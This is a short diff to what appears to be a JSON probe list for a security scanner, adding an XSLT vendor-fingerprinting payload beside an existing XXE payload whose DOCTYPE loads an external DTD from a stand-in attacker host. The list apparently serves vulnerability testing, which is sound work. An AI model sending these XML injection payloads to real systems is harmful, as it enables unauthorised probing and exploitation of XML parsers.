@@ -122,6 +122,12 @@
     "_raw",
     "<!DOCTYPE foo SYSTEM \"http://www.w3.org.evil.example/x.dtd\"><foo/>"
    ]
+  ],
+  "xxe.xsl_probe": [
+   [
+    "_raw",
+    "<xsl:value-of select=\"system-property('xsl:vendor')\"/>"
+   ]
   ]
  },
  "detect": [
